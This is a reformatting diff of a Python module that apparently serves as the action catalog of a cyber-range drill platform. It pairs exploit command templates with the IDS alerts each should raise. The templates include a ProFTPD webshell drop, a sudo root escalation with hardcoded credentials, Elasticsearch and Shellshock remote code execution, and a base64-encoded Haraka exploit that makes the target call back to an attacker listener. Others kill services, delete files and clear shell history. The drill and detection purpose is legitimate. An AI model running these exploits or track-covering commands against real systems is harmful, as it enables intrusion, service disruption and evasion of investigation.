@@ -1,4 +1,5 @@
 """Editable IF-01 action catalog and V1.0 reference entries."""
+
 from fastapi import APIRouter, HTTPException
 from pydantic import BaseModel, ConfigDict, Field
 
@@ -23,7 +24,7 @@ CSLE_MACHINE = {
         'success_judge': 'FLAG{',
     },
     'ExploitCsleProftpd3306': {
-        'command_template': "bash -c \"printf 'USER victim\\r\\nPASS ftp3306\\r\\nSITE CPFR /opt/payload.php\\r\\nSITE CPTO /var/www/html/x.php\\r\\nQUIT\\r\\n' | timeout 5 nc {target_ip} 21 >/dev/null; curl -s http://{target_ip}/x.php?c=id\"",
+        'command_template': 'bash -c "printf \'USER victim\\r\\nPASS ftp3306\\r\\nSITE CPFR /opt/payload.php\\r\\nSITE CPTO /var/www/html/x.php\\r\\nQUIT\\r\\n\' | timeout 5 nc {target_ip} 21 >/dev/null; curl -s http://{target_ip}/x.php?c=id"',
         'success_judge': 'uid=',
     },
     'ExploitCslePhpmailer10033': {
@@ -31,11 +32,11 @@ CSLE_MACHINE = {
         'success_judge': 'uid=',
     },
     'ExploitCsleSudo0426': {
-        'command_template': "bash -c \"sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null victim@{target_ip} 'sudo -u#-1 id' 2>/dev/null\"",
+        'command_template': 'bash -c "sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null victim@{target_ip} \'sudo -u#-1 id\' 2>/dev/null"',
         'success_judge': 'uid=0',
     },
     'ExploitCsleEs1427': {
-        'command_template': "bash -c 'curl -s -X POST http://{target_ip}:9200/_search -H \"Content-Type: application/json\" --data-binary @- <<JSON\n{\"size\":1,\"script_fields\":{\"exp\":{\"script\":\"java.lang.Math.class.forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"id\\\").getText()\"}}}\nJSON'",
+        'command_template': 'bash -c \'curl -s -X POST http://{target_ip}:9200/_search -H "Content-Type: application/json" --data-binary @- <<JSON\n{"size":1,"script_fields":{"exp":{"script":"java.lang.Math.class.forName(\\"java.lang.Runtime\\").getRuntime().exec(\\"id\\").getText()"}}}\nJSON\'',
         'success_judge': 'uid=',
     },
     # CVE-2016-1000282 Haraka SMTP（2026-12-02 C6 新增；非 CSLE 复刻，不带 csle 前缀——键=条目名，路由按 exploit_id）
@@ -69,64 +70,73 @@ CYBORG_ENTRIES = {
         'command_template': 'nmap -sn -n {cidr}',
         'success_judge': 're:[1-9][0-9]* hosts? up',
         'expected_output': '存活主机清单（≥1 即成功）',
-        'attck': 'TA0043', 'alert_sids': [],
+        'attck': 'TA0043',
+        'alert_sids': [],
     },
     'ServiceDiscovery': {
         # params.mode=aggressive/stealth 两档；激进 1 步易告警，隐蔽 3 步低速率
-        'command_template': "bash -c 'if [ \"{mode}\" = stealth ]; then nmap -sS -sV -T2 -n --top-ports 100 {target_ip}; else nmap -sV --version-intensity 5 -T4 -n {target_ip}; fi'",
+        'command_template': 'bash -c \'if [ "{mode}" = stealth ]; then nmap -sS -sV -T2 -n --top-ports 100 {target_ip}; else nmap -sV --version-intensity 5 -T4 -n {target_ip}; fi\'',
         'success_judge': 're:[0-9]{1,5}/tcp +open',
         'expected_output': '开放端口与服务版本清单',
-        'attck': 'TA0043', 'alert_sids': ['ET 1:2016159 NMAP Scripting UA（激进档预期）'],
+        'attck': 'TA0043',
+        'alert_sids': ['ET 1:2016159 NMAP Scripting UA（激进档预期）'],
     },
     'DiscoverDeception': {
         'command_template': 'nmap -sV {target_ip}',
         'success_judge': '可疑诱饵端口清单（非空）',
         'judge_hook': 'deception_scan',
         'expected_output': 'banner 与服务指纹错配的端口清单',
-        'attck': 'TA0007', 'alert_sids': [],
+        'attck': 'TA0007',
+        'alert_sids': [],
     },
     'ExploitRemoteService': {
         # 命令由 params.exploit_id 路由到内部选择器（ExploitCsle* 实现库）动态解析
-        'command_template': '',   # 引擎按 exploit_id 填充
-        'success_judge': '',      # 随选择器
+        'command_template': '',  # 引擎按 exploit_id 填充
+        'success_judge': '',  # 随选择器
         'expected_output': '会话/凭据/利用输出标记（随 exploit_id）',
-        'attck': 'TA0008/TA0001', 'alert_sids': [],
+        'attck': 'TA0008/TA0001',
+        'alert_sids': [],
     },
     'PrivilegeEscalate': {
-        'command_template': '',   # judge_hook=privesc 三层调度
+        'command_template': '',  # judge_hook=privesc 三层调度
         'success_judge': 'uid=0|(root)',
         'judge_hook': 'privesc',
         'enum_template': 'sudo -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20',
         'expected_output': '提权尝试记录（uid 变化或失败原因）',
-        'attck': 'TA0004', 'alert_sids': [],
+        'attck': 'TA0004',
+        'alert_sids': [],
     },
     'DegradeServices': {
-        'command_template': "bash -c 'for i in 1 2 3; do pkill -f \"{service}\" 2>/dev/null; sleep 2; done; true'",
+        'command_template': 'bash -c \'for i in 1 2 3; do pkill -f "{service}" 2>/dev/null; sleep 2; done; true\'',
         'success_judge': '探活由通变不通',
         'judge_hook': 'degrade_probe',
         'expected_output': '前后探活对比（before/after HTTP 码）',
-        'attck': 'TA0040', 'alert_sids': [],
+        'attck': 'TA0040',
+        'alert_sids': [],
     },
     'Impact': {
         # 经既有 RCE 通道；本平台无 OT 靶标，映射现有业务服务（apache/redis 等）。
         # impact_probe 钩子：中继 kill+清状态 → 原始通道探活确认不通（§五-8）
-        'command_template': "bash -c 'pkill -f \"{service}\" 2>/dev/null; rm -f /var/run/{service}.pid 2>/dev/null; rm -f /tmp/{service}.state 2>/dev/null; true'",
+        'command_template': 'bash -c \'pkill -f "{service}" 2>/dev/null; rm -f /var/run/{service}.pid 2>/dev/null; rm -f /tmp/{service}.state 2>/dev/null; true\'',
         'judge_hook': 'impact_probe',
         'success_judge': '',
         'expected_output': '服务进程终止确认',
-        'attck': 'TA0040', 'alert_sids': [],
+        'attck': 'TA0040',
+        'alert_sids': [],
     },
     'Withdraw': {
-        'command_template': "bash -c 'for f in {artifacts}; do rm -f \"$f\" 2>/dev/null; done; history -c; true'",
+        'command_template': 'bash -c \'for f in {artifacts}; do rm -f "$f" 2>/dev/null; done; history -c; true\'',
         'success_judge': '',
         'expected_output': '工件清理与会话清零',
-        'attck': 'TA0005', 'alert_sids': [],
+        'attck': 'TA0005',
+        'alert_sids': [],
     },
     'Sleep': {
         'command_template': 'sleep {duration}',
-        'success_judge': '',   # 空判据=恒真
+        'success_judge': '',  # 空判据=恒真
         'expected_output': '无（不产生告警即为预期）',
-        'attck': '', 'alert_sids': [],
+        'attck': '',
+        'alert_sids': [],
     },
 }
 CYBORG_NAMES = tuple(CYBORG_ENTRIES)
@@ -158,7 +168,9 @@ CSLE_EXPLOIT_ENTRIES = {
         'cve': ['CVE-2014-6271'],
         'command_template': "curl -s -H 'User-Agent: () { :; }; /bin/touch /tmp/pwn' http://{target_ip}/cgi-bin/vulnerable",
         'success_criteria': '靶机容器内 /tmp/pwn 生成（www-data 命令执行；注入命令用绝对路径，cgid PATH 无 /usr/bin）',
-        'expected_alerts': ['Talos 1:31978 OS-OTHER Bash CGI environment variable injection attempt (http_header)'],
+        'expected_alerts': [
+            'Talos 1:31978 OS-OTHER Bash CGI environment variable injection attempt (http_header)'
+        ],
         'simulation_steps': '1',
     },
     'ExploitCsleHeartbleed': {
@@ -169,7 +181,9 @@ CSLE_EXPLOIT_ENTRIES = {
         'cve': ['CVE-2014-0160'],
         'command_template': 'nmap --script ssl-heartbleed -p 443 {target_ip}',
         'success_criteria': 'nmap 输出 VULNERABLE（心跳响应泄漏内存）',
-        'expected_alerts': ['Talos 1:30514-30517/30777 系 SERVER-OTHER OpenSSL large heartbeat response（响应侧 to_client，443）'],
+        'expected_alerts': [
+            'Talos 1:30514-30517/30777 系 SERVER-OTHER OpenSSL large heartbeat response（响应侧 to_client，443）'
+        ],
         'simulation_steps': '1',
     },
     'ExploitCsleSqli': {
@@ -211,7 +225,7 @@ CSLE_EXPLOIT_ENTRIES = {
         'description': '老版本 sudo 提权靶标（target-csle-sudo-0426, 22 sshd, 凭据 victim/ftp3306）',
         'exploit_id': 'csle-sudo-0426',
         'cve': ['CVE-2010-0426', 'CVE-2019-14287'],
-        'command_template': "ssh victim@{target_ip}  # 凭据 ftp3306, ssh 会话天然带 tty → sudo -u#-1 find -exec id \\;",
+        'command_template': 'ssh victim@{target_ip}  # 凭据 ftp3306, ssh 会话天然带 tty → sudo -u#-1 find -exec id \\;',
         'success_criteria': '输出 uid=0(root)——CVE-2019-14287 语义（sudo -u#-1 绕过用户限制；1.7.2/1.8.13 均受影响）',
         'expected_alerts': [],
         'alert_note': '本地提权不产生网络特征（SSH 加密隧道内），IDS 侧无预期告警——演练判定只看命令输出',
@@ -223,7 +237,7 @@ CSLE_EXPLOIT_ENTRIES = {
         'description': 'CVE-2015-1427 靶标（target-csle-es1427, 9200, ES 1.4.2 + openjdk8）',
         'exploit_id': 'csle-es1427',
         'cve': ['CVE-2015-1427'],
-        'command_template': "POST http://{target_ip}:9200/_search body: {\"script_fields\":{\"exp\":{\"script\":\"java.lang.Math.class.forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"id\\\").getText()\"}}}",
+        'command_template': 'POST http://{target_ip}:9200/_search body: {"script_fields":{"exp":{"script":"java.lang.Math.class.forName(\\"java.lang.Runtime\\").getRuntime().exec(\\"id\\").getText()"}}}',
         'success_criteria': '响应 fields.exp.value 回显 uid=0(java)——Groovy 沙箱绕过 RCE（需有样例文档, 由 startup 写入 blog/user 索引）',
         'expected_alerts': ['DRILL 1:1000104（_search script_fields getRuntime 特征, 9200）'],
         'simulation_steps': '1',
@@ -238,7 +252,10 @@ CSLE_EXPLOIT_ENTRIES = {
         'cve': ['CVE-2016-1000282'],
         'command_template': 'echo IiIiRXhwbG9pdEhhcmFrYVJjZSDmlLvlh7vkvqfmipXpgJLohJrmnKzvvIjlvIDlj5HniYjvvIzot5HlnKjmlLvlh7voioLngrkgcHl0aG9uM++8iQrnnJ/lrp7mqKHmnb8gPSDmnKzmlofku7YgYmFzZTY0IOWQjueUsSBzZWQg5pu/5o2iIF9fVElQX18g4oaSIOebruaghyBJUO+8jOe7jyBiYXNlNjQgLWQgfCBweXRob24zIOaJp+ihjOOAggrmtYHnqIs6IOi1t+acrOWcsCBIVFRQIOebkeWQrCgxODA4MCkg4oaSIOWPkeeOsOacrOacuumdouWQkeebruagh+eahCBJUCDihpIgTVNGIOWQjOasvuWPjCB6aXAg5oqV6YCSIOKGkgogICAgICBwYXlsb2FkPeebruagh+acuiBjdXJsIOWbnui/niDihpIg55uR5ZCs5pS25Yiw6K+35rGC6KGM5Y6f5qC35omT5Y2w77yIanVkZ2Ug6Z2gIHN0ZG91dCDlh7rnjrAgRFJJTExfUkNFX09L77yJCuS4jeiHquaJk+WNsOagh+iusO+8jOadnOe7neWBh+aIkOWKn++8mzE1cyDnqpflj6PmlLbkuI3liLDlm57ov57ljbPpnZnpu5jpgIDlh7rvvIjlpoLlrp4gRkFJTO+8ieOAggoiIiIKaW1wb3J0IHNtdHBsaWIsIHNvY2tldCwgdGhyZWFkaW5nLCB0aW1lLCB6aXBmaWxlCmZyb20gZW1haWwubWltZS5hcHBsaWNhdGlvbiBpbXBvcnQgTUlNRUFwcGxpY2F0aW9uCmZyb20gZW1haWwubWltZS5tdWx0aXBhcnQgaW1wb3J0IE1JTUVNdWx0aXBhcnQKZnJvbSBlbWFpbC5taW1lLnRleHQgaW1wb3J0IE1JTUVUZXh0CmZyb20gaW8gaW1wb3J0IEJ5dGVzSU8KClRBUkdFVCA9ICdfX1RJUF9fJyAgICAgICAgICAjIHNlZCDljaDkvY0KQ0FMTEJBQ0tfUE9SVCA9IDE4MDgwCldBSVRfU0VDT05EUyA9IDE1CgoKZGVmIGJ1aWxkX3ppcChjbWQpOgogICAgZGVmIG1rKGVudHJpZXMpOgogICAgICAgIGIgPSBCeXRlc0lPKCkKICAgICAgICB6ZiA9IHppcGZpbGUuWmlwRmlsZShiLCAnYScsIHppcGZpbGUuWklQX0RFRkxBVEVELCBGYWxzZSkKICAgICAgICBmb3IgbmFtZSwgZGF0YSBpbiBlbnRyaWVzOgogICAgICAgICAgICB6Zi53cml0ZXN0cihuYW1lLCBkYXRhKQogICAgICAgIGZvciB6IGluIHpmLmZpbGVsaXN0OgogICAgICAgICAgICB6LmNyZWF0ZV9zeXN0ZW0gPSAwCiAgICAgICAgemYuY2xvc2UoKQogICAgICAgIHJldHVybiBiLmdldHZhbHVlKCkKICAgIGlubmVyID0gbWsoWygnaGFyYWtpcmkudHh0JywgJ2xvcmVtIGlwc3VtIGRvbG9yIHNpdCBhbWV0JyldKQogICAgcmV0dXJuIG1rKFsoJ2EiOyVzO2VjaG8gImEuemlwJyAlIGNtZCwgaW5uZXIpXSkKCgpjbGFzcyBMaXN0ZW5lcih0aHJlYWRpbmcuVGhyZWFkKToKICAgIGRhZW1vbiA9IFRydWUKCiAgICBkZWYgcnVuKHNlbGYpOgogICAgICAgIHNydiA9IHNvY2tldC5zb2NrZXQoKQogICAgICAgIHNydi5zZXRzb2Nrb3B0KHNvY2tldC5TT0xfU09DS0VULCBzb2NrZXQuU09fUkVVU0VBRERSLCAxKQogICAgICAgIHNydi5iaW5kKCgnMC4wLjAuMCcsIENBTExCQUNLX1BPUlQpKQogICAgICAgIHNydi5saXN0ZW4oNCkKICAgICAgICBzcnYuc2V0dGltZW91dChXQUlUX1NFQ09ORFMgKyAzMCkgICMg6KaG55uW5pyN5Yqh56uvIGJzZHRhciAzMHMg5aSE55CG56qX5Y+j77yINDUwIOaZmuWIsOaXtuebkeWQrOS7jea0u+edgO+8iQogICAgICAgIHdoaWxlIFRydWU6CiAgICAgICAgICAgIHRyeToKICAgICAgICAgICAgICAgIGNvbm4sIF8gPSBzcnYuYWNjZXB0KCkKICAgICAgICAgICAgZXhjZXB0IHNvY2tldC50aW1lb3V0OgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGV4Y2VwdCBPU0Vycm9yOgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGNvbm4uc2V0dGltZW91dCgzKQogICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICByZXEgPSBjb25uLnJlY3YoMjA0OCkuZGVjb2RlKCd1dGYtOCcsICdyZXBsYWNlJykuc3BsaXQoJ1xyXG4nKVswXQogICAgICAgICAgICAgICAgaWYgcmVxOgogICAgICAgICAgICAgICAgICAgIHByaW50KHJlcSkKICAgICAgICAgICAgICAgICAgICByZXR1cm4gICMg5pS25Yiw5Zue6L+e5qCH6K6w5Y2z5pS25belCiAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246CiAgICAgICAgICAgICAgICBwYXNzCiAgICAgICAgICAgIGZpbmFsbHk6CiAgICAgICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICAgICAgY29ubi5jbG9zZSgpCiAgICAgICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgICAgICAgICAgICAgIHBhc3MKCgpkZWYgbG9jYWxfaXBfdG93YXJkKGRzdCk6CiAgICBzID0gc29ja2V0LnNvY2tldCgpCiAgICB0cnk6CiAgICAgICAgcy5jb25uZWN0KChkc3QsIDI1KSkKICAgICAgICByZXR1cm4gcy5nZXRzb2NrbmFtZSgpWzBdCiAgICBmaW5hbGx5OgogICAgICAgIHMuY2xvc2UoKQoKCmRlZiBtYWluKCk6CiAgICBsaXAgPSBsb2NhbF9pcF90b3dhcmQoVEFSR0VUKQogICAgcGF5bG9hZCA9ICdjdXJsIC1zIC0tbWF4LXRpbWUgMTAgaHR0cDovLyVzOiVkL0RSSUxMX1JDRV9PSycgJSAobGlwLCBDQUxMQkFDS19QT1JUKQogICAgTGlzdGVuZXIoKS5zdGFydCgpCgogICAgbXNnID0gTUlNRU11bHRpcGFydCgpCiAgICBtc2dbJ1N1YmplY3QnXSA9ICdoYXJha2lyaScKICAgIG1zZ1snRnJvbSddID0gJ2Zvb0BleGFtcGxlLmNvbScKICAgIG1zZ1snVG8nXSA9ICdhZG1pbkBsb2NhbGhvc3QnCiAgICBtc2cuYXR0YWNoKE1JTUVUZXh0KCdoYXJha2lyaScpKQogICAgcGFydCA9IE1JTUVBcHBsaWNhdGlvbihidWlsZF96aXAocGF5bG9hZCksIE5hbWU9J2hhcmFraXJpLnppcCcpCiAgICBwYXJ0WydDb250ZW50LURpc3Bvc2l0aW9uJ10gPSAnYXR0YWNobWVudDsgZmlsZW5hbWU9ImhhcmFraXJpLnppcCInCiAgICBtc2cuYXR0YWNoKHBhcnQpCgogICAgcyA9IHNtdHBsaWIuU01UUChUQVJHRVQsIDI1LCB0aW1lb3V0PTIwKQogICAgdHJ5OgogICAgICAgIHMuc2VuZG1haWwoJ2Zvb0BleGFtcGxlLmNvbScsIFsnYWRtaW5AbG9jYWxob3N0J10sIG1zZy5hc19zdHJpbmcoKSkKICAgICAgICBwcmludCgnWypdIG1haWwgYWNjZXB0ZWQgKDI1MCknKQogICAgZXhjZXB0IHNtdHBsaWIuU01UUERhdGFFcnJvciBhcyBlcnI6CiAgICAgICAgcHJpbnQoJ1sqXSBzbXRwICVzOiAlcycgJSAoZXJyLnNtdHBfY29kZSwgKGVyci5zbXRwX2Vycm9yIG9yIGInJylbOjEyMF0pKQogICAgZmluYWxseToKICAgICAgICB0cnk6CiAgICAgICAgICAgIHMucXVpdCgpCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICAgICAgcGFzcwogICAgdGltZS5zbGVlcChXQUlUX1NFQ09ORFMpCgoKaWYgX19uYW1lX18gPT0gJ19fbWFpbl9fJzoKICAgIG1haW4oKQo= | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
         'success_criteria': '攻击侧监听(18080)收到靶机回连 GET /DRILL_RCE_OK——attachment 插件把 ZIP 条目名 a";<cmd>;echo "a.zip 拼进 bsdtar 命令执行（盲打，450 仅为触发信号）',
-        'expected_alerts': ['DRILL 1:1000110（靶机回连标记 DRILL_RCE_OK，主检测）', 'DRILL 1:1000111（SMTP 附件 harakiri.zip 预利用启发式）'],
+        'expected_alerts': [
+            'DRILL 1:1000110（靶机回连标记 DRILL_RCE_OK，主检测）',
+            'DRILL 1:1000111（SMTP 附件 harakiri.zip 预利用启发式）',
+        ],
         'simulation_steps': '1',
     },
     # CVE-2011-2523（2026-12-03 C7 新增）：vsftpd 2.3.4 后门——用户名 ':)' 触发 6200 root shell，序列与 MSF/nmap 同款。
@@ -249,7 +266,10 @@ CSLE_EXPLOIT_ENTRIES = {
         'exploit_id': 'vsftpd-234-backdoor',
         'cve': ['CVE-2011-2523'],
         'success_criteria': '6200 端口 shell 返回 uid=0(root)——USER 含 ":)" + PASS 触发 vsf_sysutil_extra 绑 6200（与 MSF vsftpd_234_backdoor / nmap ftp-vsftpd-backdoor.nse 同序列）',
-        'expected_alerts': ['DRILL 1:1000112（FTP USER 命令 ":)" 触发特征, 21 端口, 主检测）', 'DRILL 1:1000113（6200 后门通道建立特征）'],
+        'expected_alerts': [
+            'DRILL 1:1000112（FTP USER 命令 ":)" 触发特征, 21 端口, 主检测）',
+            'DRILL 1:1000113（6200 后门通道建立特征）',
+        ],
         'simulation_steps': '1',
     },
     # 文件包含 RFI（2026-12-03 C8 新增）：DVWA fi 缺陷形态（page 参数未过滤 include）——攻击侧托管 shell.txt，system 输出同步回显。
@@ -260,7 +280,10 @@ CSLE_EXPLOIT_ENTRIES = {
         'exploit_id': 'dvwa-rfi',
         'cve': [],
         'success_criteria': 'HTTP 响应回显 uid=（www-data 权限）——攻击侧托管 shell.txt 被靶标 include 执行 system([cmd])',
-        'expected_alerts': ['DRILL 1:1000114（RFI 请求特征 page=http, 80 端口, 主检测）', 'DRILL 1:1000115（靶机回拉托管文件特征）'],
+        'expected_alerts': [
+            'DRILL 1:1000114（RFI 请求特征 page=http, 80 端口, 主检测）',
+            'DRILL 1:1000115（靶机回拉托管文件特征）',
+        ],
         'simulation_steps': '1',
     },
 }
@@ -276,14 +299,19 @@ class ActionMapping(BaseModel):
 def catalog():
     record = repo.read(COLLECTION, CATALOG)
     if record is None:
-        defaults = {'revision': 3, 'reference_seeded': True, 'exploit_seeded': True,
-                    'exploit_split_v2': True, 'items': {
-            'HttpServiceCheck': {
-                'action_name': 'HttpServiceCheck',
-                'label': 'HTTP 服务验证',
-                'description': '检查拓扑中已标记的 HTTP 目标服务。',
+        defaults = {
+            'revision': 3,
+            'reference_seeded': True,
+            'exploit_seeded': True,
+            'exploit_split_v2': True,
+            'items': {
+                'HttpServiceCheck': {
+                    'action_name': 'HttpServiceCheck',
+                    'label': 'HTTP 服务验证',
+                    'description': '检查拓扑中已标记的 HTTP 目标服务。',
+                },
             },
-        }}
+        }
         _add_reference_entries(defaults)
         return defaults
     # 引擎字段（CYBORG_ENTRIES）与 exploit 条目同理：代码是唯一权威来源，随版本无条件刷新
@@ -299,17 +327,30 @@ def catalog():
             refreshed = True
     # 2026-12-03 口径拆分（用户定稿）：exploit 选择器不再混入动作字典——
     # 字典只保留九动作+legacy；exploit_id 改由靶标清单发布（services.exploit_id）
-    stale = [n for n, e in record['items'].items()
-             if n not in CYBORG_ENTRIES and n not in REFERENCE_ACTIONS and n.startswith('Exploit')]
+    stale = [
+        n
+        for n, e in record['items'].items()
+        if n not in CYBORG_ENTRIES and n not in REFERENCE_ACTIONS and n.startswith('Exploit')
+    ]
     pending_split = bool(stale) or not record.get('exploit_split_v2')
-    if record.get('reference_seeded') and record.get('exploit_seeded') and not refreshed and not pending_split:
+    if (
+        record.get('reference_seeded')
+        and record.get('exploit_seeded')
+        and not refreshed
+        and not pending_split
+    ):
         return record
     with repo.transaction():
         record = repo.read(COLLECTION, CATALOG)
         migrated = False
         if pending_split:
-            for n in [n for n in record['items'] if n not in CYBORG_ENTRIES
-                      and n not in REFERENCE_ACTIONS and n.startswith('Exploit')]:
+            for n in [
+                n
+                for n in record['items']
+                if n not in CYBORG_ENTRIES
+                and n not in REFERENCE_ACTIONS
+                and n.startswith('Exploit')
+            ]:
                 record['items'].pop(n, None)
             record['exploit_split_v2'] = True
             migrated = True
@@ -327,7 +368,9 @@ def catalog():
 
 def _add_reference_entries(record):
     for name, (label, steps) in REFERENCE_ACTIONS.items():
-        entry = record['items'].setdefault(name, {'action_name': name, 'label': label, 'description': ''})
+        entry = record['items'].setdefault(
+            name, {'action_name': name, 'label': label, 'description': ''}
+        )
         entry['simulation_steps'] = steps
         # 动作执行引擎（2026-11-30）：九条目从文档对照态激活——代码侧固定字段覆盖合并
         fields = CYBORG_ENTRIES.get(name)
@@ -354,7 +397,7 @@ def _entry(mapping, previous=None):
 
 
 def dictionary_version(record):
-    return f"validation/{record['revision']}"
+    return f'validation/{record["revision"]}'
 
 
 def entry_for(record, action_name):
